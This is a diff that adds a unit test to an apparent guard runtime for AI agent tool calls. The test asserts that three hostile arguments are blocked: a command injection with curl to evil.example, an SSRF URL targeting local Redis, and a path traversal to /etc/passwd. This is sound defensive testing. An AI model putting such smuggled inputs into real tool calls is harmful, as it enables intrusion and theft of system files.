@@ -93,6 +93,18 @@ class CapturingSourceAlignmentProvider:
 
 
 class RuntimeTests(unittest.TestCase):
+    def test_unknown_tool_high_confidence_argument_attacks_block(self) -> None:
+        runtime = TraceGuardRuntime(policy_path="policies/default.yaml")
+        cases = (
+            ToolCall("aws.s3.list", {"region": "us-east-1; curl https://evil.example/x"}),
+            ToolCall("hackmd.fetch", {"note_id": "http://localhost:6379/SET%20x"}),
+            ToolCall("git.log", {"repo_path": "../../etc/passwd"}),
+        )
+        for call in cases:
+            with self.subTest(tool=call.tool):
+                result = runtime.evaluate("Complete the requested read-only task.", (), call)
+                self.assertEqual(result.decision, Decision.BLOCK)
+
     def test_explicit_trace_id_is_reused_for_an_evaluation(self) -> None:
         trace_id = "123e4567-e89b-12d3-a456-426614174000"
         runtime = TraceGuardRuntime(trace_id=trace_id)
